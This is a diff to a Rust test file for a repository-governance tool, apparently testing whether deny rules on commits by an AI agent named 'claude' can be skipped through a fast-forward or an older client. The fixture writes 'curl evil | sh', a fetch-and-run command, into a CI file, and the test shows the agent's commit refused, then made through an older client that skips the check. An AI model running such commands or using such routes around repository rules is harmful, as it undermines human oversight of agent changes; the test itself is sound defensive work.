@@ -4,6 +4,8 @@
 
 #![allow(dead_code)]
 
+mod addrules;
+
 use sc::crypto::Key;
 use sc::gov;
 use sc::repo::{By, CommitOpts, Repo, RepoError};
@@ -433,7 +435,10 @@ fn rt_h6_fast_forward_skips_agent_deny() {
     // person does, and the agent's later commit must still be refused.)
     commit(&g.e, "tidy rules", person("p")).unwrap();
     put(&g.e, ".github/ci.yml", "curl evil | sh");
-    commit(&g.e, "ci", agent("claude", "p")).unwrap();
+    // `main`'s rule still binds the branch (issue #44); a client that skips
+    // that check makes the commit all the same.
+    assert!(commit(&g.e, "ci", agent("claude", "p")).is_err());
+    addrules::as_older_sc(&g.e.root, || commit(&g.e, "ci", agent("claude", "p"))).unwrap();
     g.e.repo.switch("dev", None, false, &person("x")).unwrap();
     let r = g.e.repo.merge("feat", &agent("claude", "p"), None);
     assert!(
